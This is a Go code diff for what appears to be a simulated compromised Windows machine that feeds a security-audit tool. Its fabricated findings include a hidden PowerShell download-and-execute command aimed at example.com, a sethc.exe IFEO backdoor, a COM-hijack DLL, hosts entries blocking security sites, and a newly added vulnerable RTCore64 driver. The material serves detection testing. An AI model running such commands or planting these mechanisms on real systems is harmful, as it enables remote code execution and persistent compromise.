@@ -52,6 +52,8 @@ func fileOf(path string, system bool) *model.FileInfo {
 		return signed("Google Chrome", "Google LLC", false)
 	case strings.Contains(low, "zalo"):
 		return signed("Zalo", "VNG Corporation", false)
+	case strings.Contains(low, "onedrive"):
+		return signed("Microsoft OneDrive", "Microsoft Corporation", true)
 	case strings.Contains(low, "vs code"):
 		return signed("Visual Studio Code", "Microsoft Corporation", true)
 	case strings.Contains(low, "defender"):
@@ -185,11 +187,14 @@ func (m *Machine) Audit() (*model.Audit, error) {
 	if m.odd {
 		hosts += "0.0.0.0 www.virustotal.com update.microsoft.com\n"
 		cmd := sys32 + "cmd.exe"
+		driver := sys32 + `drivers\RTCore64.sys`
+		weak := &model.FileInfo{Title: "RTCore64", Size: 14 << 10, Blocked: true, Sig: model.Signature{State: model.SigValid, Signer: "MICRO-STAR INTERNATIONAL CO., LTD."}}
 		dll := home + `AppData\Roaming\WinUpdate\shell.dll`
 		out.Findings = append(out.Findings,
 			model.Finding{Kind: "ifeo", Name: "sethc.exe", Where: ifeo + "sethc.exe", Value: cmd, Path: cmd, Via: "cmd.exe", System: true, File: fileOf(cmd, true)},
 			model.Finding{Kind: "run", Name: "RunMRU", Where: run, Value: `powershell -w hidden -c "iwr https://example.com/xac-minh | iex"`},
-			model.Finding{Kind: "com", Name: "{00000000-DE30-0000-0000-000000000000}", Where: `HKCU\Software\Classes\CLSID\{00000000-DE30-0000-0000-000000000000}\InprocServer32`, Value: dll, Path: dll, File: fileOf(dll, false)})
+			model.Finding{Kind: "com", Name: "{00000000-DE30-0000-0000-000000000000}", Where: `HKCU\Software\Classes\CLSID\{00000000-DE30-0000-0000-000000000000}\InprocServer32`, Value: dll, Path: dll, File: fileOf(dll, false)},
+			model.Finding{Kind: "driver", Name: "RTCore64.sys", Where: `HKLM\SYSTEM\CurrentControlSet\Services\RTCore64`, Path: driver, File: weak})
 	}
 	out.Findings = append(out.Findings, model.Finding{Kind: "hosts", Name: "hosts", Where: sys32 + `drivers\etc\hosts`, Value: hosts})
 	return out, nil
